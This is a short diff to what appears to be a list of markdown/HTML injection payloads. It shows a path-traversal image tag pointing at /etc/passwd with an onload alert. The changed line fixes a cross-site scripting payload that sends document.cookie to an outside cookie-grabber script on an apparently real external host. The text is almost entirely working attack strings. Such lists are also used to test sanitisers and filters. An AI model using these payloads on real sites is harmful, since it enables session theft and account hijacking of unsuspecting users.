@@ -10,4 +10,4 @@
 [</a></p>"<img src="../../../../../../../../../../../../../../../../../../../../etc/passwd" onload=alert()>]()
 
 
-[</a></p><img src="http://malanz62.altervista.org/xss/grabber.php?cookie="+escape(document.cookie)]()
+[</a></p><img src="http://malanz62.altervista.org/xss/grabber.php?cookie="+escape(document.cookie)>]()
